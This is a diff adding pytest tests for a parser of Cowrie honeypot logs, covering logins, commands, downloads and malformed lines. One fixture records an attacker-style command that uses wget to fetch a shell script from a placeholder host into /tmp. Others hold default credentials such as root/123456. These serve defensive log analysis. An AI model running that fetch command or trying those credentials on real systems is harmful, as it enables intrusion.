@@ -109,3 +109,49 @@ def test_line_parser_does_not_roll_over_on_normal_month_change():
 def test_unknown_source_type_raises():
     with pytest.raises(ValueError):
         parse_line("windows", "anything")
+
+
+# --- Cowrie honeypot (JSON lines) ---------------------------------------------------
+def _cowrie(**rec):
+    import json
+    base = {"timestamp": "2026-12-08T03:12:45.123456Z", "src_ip": "45.95.168.12", "session": "a1b2"}
+    return json.dumps({**base, **rec})
+
+
+def test_cowrie_failed_login_keeps_username_and_password():
+    from app.parsers import parse_cowrie_line
+    ev = parse_cowrie_line(_cowrie(eventid="cowrie.login.failed", username="root", password="123456"))
+    assert (ev.event_type, ev.username, ev.password) == ("auth_failure", "root", "123456")
+    assert ev.event_time == datetime(2026, 12, 8, 3, 12, 45, 123456, tzinfo=timezone.utc)
+
+
+def test_cowrie_success_is_a_honeypot_login_not_a_real_one():
+    from app.parsers import parse_cowrie_line
+    ev = parse_cowrie_line(_cowrie(eventid="cowrie.login.success", username="root", password="admin"))
+    assert ev.event_type == "honeypot_login"     # must never feed the real-compromise rule
+
+
+def test_cowrie_commands_and_downloads():
+    from app.parsers import parse_cowrie_line
+    cmd = parse_cowrie_line(_cowrie(eventid="cowrie.command.input", input="cd /tmp; wget http://x.test/a.sh"))
+    dl = parse_cowrie_line(_cowrie(eventid="cowrie.session.file_download", url="http://x.test/a.sh", shasum="ab"))
+    assert (cmd.event_type, cmd.command) == ("shell_command", "cd /tmp; wget http://x.test/a.sh")
+    assert (dl.event_type, dl.command) == ("file_download", "http://x.test/a.sh")
+
+
+@pytest.mark.parametrize("line", [
+    "not json",
+    "[1, 2, 3]",
+    _cowrie(eventid="cowrie.session.connect"),                   # not an event we store
+    _cowrie(eventid="cowrie.login.failed", src_ip="999.1.1.1"),  # bad IP
+    _cowrie(eventid="cowrie.login.failed", timestamp="yesterday"),
+])
+def test_cowrie_lines_that_are_skipped(line):
+    from app.parsers import parse_cowrie_line
+    assert parse_cowrie_line(line) is None
+
+
+def test_line_parser_handles_honeypot():
+    from app.parsers import LineParser
+    ev = LineParser("honeypot")(_cowrie(eventid="cowrie.login.failed", username="pi", password="raspberry"))
+    assert ev.username == "pi"
